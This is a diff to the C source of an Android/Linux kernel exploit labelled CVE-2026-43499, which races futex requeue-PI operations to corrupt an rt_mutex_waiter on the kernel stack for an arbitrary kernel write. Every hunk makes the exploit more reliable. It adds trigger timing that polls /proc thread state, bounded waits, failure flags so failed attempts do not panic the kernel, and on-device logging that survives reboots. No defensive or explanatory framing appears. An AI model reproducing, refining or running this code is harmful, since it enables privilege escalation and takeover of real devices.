@@ -34,6 +34,7 @@
 #include <unistd.h>
 
 #include "utils.h"
+#include "exp64/payload.h"
 
 #ifndef pr_debug
 #define pr_debug(fmt, ...) ((void)0)
@@ -50,9 +51,7 @@ FILE *g_logfile = NULL;
 #define WAITER_RT_PRIO      99
 #define CONSUMER_RT_PRIO    98
 
-/* Payload: 16 uint64_t words = 128 bytes, written by exp_stack_once(). */
-#define EXP_BUFFER_BYTES 128
-#define EXP_BUFFER_WORDS (EXP_BUFFER_BYTES / sizeof(uint64_t))
+/* Payload: EXP_BUFFER_BYTES bytes, layout in exp64/payload.h. */
 
 /* ------------------------------------------------------------------ */
 /*  Shared state                                                       */
@@ -68,6 +67,7 @@ static atomic_int g_waiter_waiting;
 static atomic_int g_owner_started;
 atomic_int g_consumer_go;
 atomic_int g_consumer_done;
+atomic_int g_stamp_failed;
 static uint64_t g_payload_buffer[EXP_BUFFER_WORDS];
 
 /*
@@ -168,7 +168,10 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
     atomic_store(&g_waiter_tid, tid);
 
     /* Pre-create the cleanup holder before any dangling pi_blocked_on exists. */
-    pthread_create(&g_clean_thread, NULL, clean_holder, NULL);
+    if (pthread_create(&g_clean_thread, NULL, clean_holder, NULL) != 0) {
+        pr_warning("waiter: cleanup holder spawn failed errno=%d\n", errno);
+        return NULL;
+    }
 
     /*
      * FIFO preset is opt-in (exp64_RT=1, e.g. QEMU-root runs).  Default is
@@ -208,9 +211,15 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
      * This allocates rt_mutex_waiter on our kernel stack and sets
      * our ->pi_blocked_on to point at it.
      */
-    struct timespec timeout;
-    syscall(__NR_clock_gettime, CLOCK_MONOTONIC, &timeout);
-    timeout.tv_sec += WAITER_WAIT_SEC;
+    struct timespec now = {0};
+    if (syscall(__NR_clock_gettime, CLOCK_MONOTONIC, &now) != 0) {
+        now.tv_sec = 0;
+        now.tv_nsec = 0;
+    }
+    struct timespec timeout = {
+        .tv_sec  = now.tv_sec + WAITER_WAIT_SEC,
+        .tv_nsec = now.tv_nsec,
+    };
 
     atomic_store(&g_waiter_waiting, 1);
 
@@ -275,30 +284,83 @@ static void *owner_thread(void *arg __attribute__((unused))) {
 /*  Thread: consumer                                                   */
 /* ------------------------------------------------------------------ */
 
+/* 1 = task is sleeping (S/D), 0 = running/other, -1 = unreadable. */
+static int thread_sleeping(int tid) {
+    char path[64];
+    char buf[256];
+    snprintf(path, sizeof(path), "/proc/self/task/%d/stat", tid);
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0)
+        return -1;
+    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return -1;
+    buf[n] = 0;
+    char *p = strrchr(buf, ')');
+    if (!p || p[1] != ' ' || p[2] == 0)
+        return -1;
+    return (p[2] == 'S' || p[2] == 'D') ? 1 : 0;
+}
+
 static void *consumer_thread(void *arg __attribute__((unused))) {
     pin_to_core(3);
     int tid = 0;
     while (!(tid = atomic_load(&g_waiter_tid)))
         usleep(1000);
 
-    while (!atomic_load(&g_consumer_go))
-        ;
+    while (!atomic_load(&g_consumer_go) && !atomic_load(&g_stamp_failed))
+        __asm__ __volatile__("yield" ::: "memory");
 
-    /* WLZ: the stamp thread is *blocked inside do_select* (pselect6) when
-     * the consumer fires, so a settle delay is both harmless and necessary:
-     * the fd_set bitmaps are copied a few microseconds after g_consumer_go
-     * is raised, and nothing can clobber them afterwards while the thread
-     * sleeps.  15..50 ms covers scheduling jitter on the device.
-     * Tunable via exp64_CONSUMER_DELAY_US for experiments. */
-    {
-        const char *d = getenv("exp64_CONSUMER_DELAY_US");
-        long delay_us = d ? atol(d) : 20000;
-        if (delay_us > 0)
-            usleep(delay_us);
+    if (atomic_load(&g_stamp_failed)) {
+        pr_warning("consumer: stamp failed (fd layout); not triggering\n");
+        atomic_store(&g_consumer_done, 1);
+        return NULL;
     }
 
-    if (!atomic_load(&g_consumer_go)) {
+    /* g_consumer_go is raised *before* pselect6 is issued, so a fixed delay
+     * is only a bet on the scheduler.  Poll this thread's state instead:
+     * 'S'/'D' means it has already copied the fd_sets into the kernel stack
+     * and is blocked inside do_select, i.e. the stamped rt_mutex_waiter is
+     * live.  Firing earlier walks nothing (no arb-write) or stale memory
+     * (rt_mutex_adjust_prio_chain panic).
+     *
+     * Fallback when /proc is unreadable: the old fixed 20 ms settle. */
+    int parked = -1;
+    for (int i = 0; i < 1000; i++) {
+        if (atomic_load(&g_stamp_failed))
+            break;
+        parked = thread_sleeping(tid);
+        if (parked == 1)
+            break;
+        usleep(200);
+    }
+    if (atomic_load(&g_stamp_failed)) {
+        pr_warning("consumer: stamp failed before park; not triggering\n");
+        atomic_store(&g_consumer_done, 1);
+        return NULL;
+    }
+    if (parked == 1) {
+        const char *d = getenv("exp64_CONSUMER_DELAY_US");
+        long delay_us = d ? atol(d) : 0;
+        if (delay_us > 0)
+            usleep(delay_us);
+        pr_info("consumer: waiter parked, firing trigger\n");
+    } else if (parked < 0) {
+        pr_warning("consumer: /proc stat unreadable, fallback 20ms delay\n");
+        usleep(20000);
+    } else {
+        /* Never reached the kernel wait: no arb-write happened.  Fail this
+         * attempt cleanly instead of walking an unarmed chain. */
+        pr_warning("consumer: waiter never parked; not triggering\n");
+        atomic_store(&g_stamp_failed, 1);
+        atomic_store(&g_consumer_done, 1);
+        return NULL;
+    }
+
+    if (atomic_load(&g_stamp_failed) || !atomic_load(&g_consumer_go)) {
         pr_warning("consumer: missed the window\n");
+        atomic_store(&g_consumer_done, 1);
         return NULL;
     }
 
@@ -367,6 +429,9 @@ int main(int argc, char **argv) {
     }
 
     setvbuf(stdout, NULL, _IONBF, 0);
+    /* Inherited EXP_LOG=1 makes the stage append to /data/local/tmp/exp.log,
+     * so consumer/trigger diagnostics survive a device reboot. */
+    open_log();
     pr_info("CVE-2026-43499 WLZ-AN00 pid=%d\n", getpid());
 
     pthread_t waiter, owner, consumer;
@@ -380,16 +445,26 @@ int main(int argc, char **argv) {
     sa.sa_flags = 0;
     sigaction(SIGUSR1, &sa, NULL);
 
-    pthread_create(&waiter,   NULL, waiter_thread,   NULL);
-    pthread_create(&owner,    NULL, owner_thread,    NULL);
-    pthread_create(&consumer, NULL, consumer_thread, NULL);
+    if (pthread_create(&waiter,   NULL, waiter_thread,   NULL) != 0 ||
+        pthread_create(&owner,    NULL, owner_thread,    NULL) != 0 ||
+        pthread_create(&consumer, NULL, consumer_thread, NULL) != 0) {
+        pr_warning("main: thread spawn failed errno=%d\n", errno);
+        return 1;
+    }
 
     /* Wait until waiter is inside FUTEX_WAIT_REQUEUE_PI and owner
-     * has started (blocked on pi_chain).
+     * has started (blocked on pi_chain).  Bounded so a dead thread cannot
+     * park the whole attempt forever.
      */
-    while (!atomic_load(&g_waiter_waiting) ||
-           !atomic_load(&g_owner_started))
+    for (int i = 0;
+         i < 5000 &&
+         (!atomic_load(&g_waiter_waiting) || !atomic_load(&g_owner_started));
+         i++)
         usleep(1000);
+    if (!atomic_load(&g_waiter_waiting) || !atomic_load(&g_owner_started)) {
+        pr_warning("main: waiter/owner did not arm within 5s, aborting\n");
+        return 1;
+    }
 
     /* Give the scheduler a moment to settle. */
     usleep(200000);
@@ -407,9 +482,9 @@ int main(int argc, char **argv) {
     pr_debug("main: CMP_REQUEUE_PI returned (errno=%d should be 35(EDEADLK))\n",
              errno);
 
-    /* Wait for the exploit chain to finish (or crash). */
-    while (!atomic_load(&g_consumer_done))
-        usleep(5000);
+    /* Wait for the exploit chain to finish (or fail early). */
+    for (int i = 0; i < 5000 && !atomic_load(&g_consumer_done); i++)
+        usleep(1000);
 
     /* Break the stamp thread out of pselect6 and wait (bounded) for it to
      * null the dangling pi_blocked_on via pi_cleanup_self(). */
@@ -434,6 +509,10 @@ int main(int argc, char **argv) {
      * We keep it parked anyway (cheap, avoids a zombie the parent never
      * reaps) so a future cleanup change can never reintroduce the old
      * "tear down a live pi_blocked_on" class of panic. */
+    if (atomic_load(&g_stamp_failed)) {
+        pr_warning("main: stamp failed; reporting failure (no trigger)\n");
+        _exit(1);
+    }
     int done_fd = argc > 2 ? atoi(argv[2]) : -1;
     if (done_fd >= 0) {
         ssize_t wr = write(done_fd, "D", 1);
